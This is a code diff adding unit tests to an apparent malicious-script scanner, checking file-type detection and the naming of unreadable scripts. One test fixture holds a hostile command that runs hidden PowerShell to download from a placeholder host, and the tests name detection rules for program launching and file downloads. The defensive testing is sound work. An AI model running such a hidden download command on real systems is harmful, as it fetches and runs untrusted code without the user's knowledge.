@@ -225,6 +225,20 @@ class Scan(unittest.TestCase):
             self.assertLessEqual({"starts programs", "hides a command", "downloads files"},
                                  {rule for _, rule in scan.scan(data, "a.ps1").hits})
 
+    def test_odd_bytes_do_not_hide_a_script(self):
+        code = b'os.execute("powershell -w hidden iwr http://a.example/x")\n'
+        for start in (b'local a = "\0"\n', b"--\0\n", b"\xef\xbb\xbf--\0\x01\x02\n", "-- \u043f\u0440\u0438\0\n".encode()):
+            self.assertEqual(files.kind(start + code), "text", start)
+            self.assertIn("starts programs", self.rules(start + code), start)
+        texture = b"VTF\0\7\0\0\0\2\0\0\0P\0\0\0\0\4\0\4" + b"~" * 4000
+        for data in (texture, b"\xff\xd8\xff\xe0\0\x10JFIF\0\1\1" + b"a" * 4000, bytes(range(256)) * 16, bytes(100)):
+            self.assertEqual(files.kind(data), "binary", data[:20])
+
+    def test_unreadable_scripts_are_named(self):
+        folder = Files.folder(self, **{"a.lua": b"--" + bytes(600), "b.txt": b"--" + bytes(600), "c.dat": bytes(600)})
+        _, skipped = report.check(folder, 1)
+        self.assertEqual(sorted(os.path.basename(e.name) for e in skipped), ["a.lua", "b.txt"])
+
     def test_switched_off_code(self):
         for source in (b'--[[ os.execute("x") ]] print(1)', b'-- os.execute("x")\nprint(1)', b"--[==[ ]] os.execute('x') ]==]"):
             found = scan.scan(source)
